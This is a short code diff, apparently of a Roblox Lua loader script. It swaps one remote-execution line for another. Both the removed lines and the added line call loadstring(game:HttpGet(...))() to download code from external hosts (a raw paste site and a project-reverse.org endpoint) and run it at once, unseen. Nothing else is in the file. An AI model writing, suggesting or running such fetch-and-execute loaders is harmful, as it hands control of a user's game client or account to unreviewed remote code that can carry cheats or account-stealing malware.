@@ -1,4 +1,1 @@
-ID="4c78314a-bc55-43c0-9947-1c9db37afdab"
-RUN_AFTER=loadstring(game:HttpGet("https://pastefy.app/bVftKKAe/raw"))()
-
-loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjRjNzgzMTRhLWJjNTUtNDNjMC05OTQ3LTFjOWRiMzdhZmRhYiIsImtpbmQiOiJsb2FkZXIifQ"))()
+loadstring(game:HttpGet("https://project-reverse.org/api/run/a8398fe52f3546cf85a82a3a6b72b174"))()
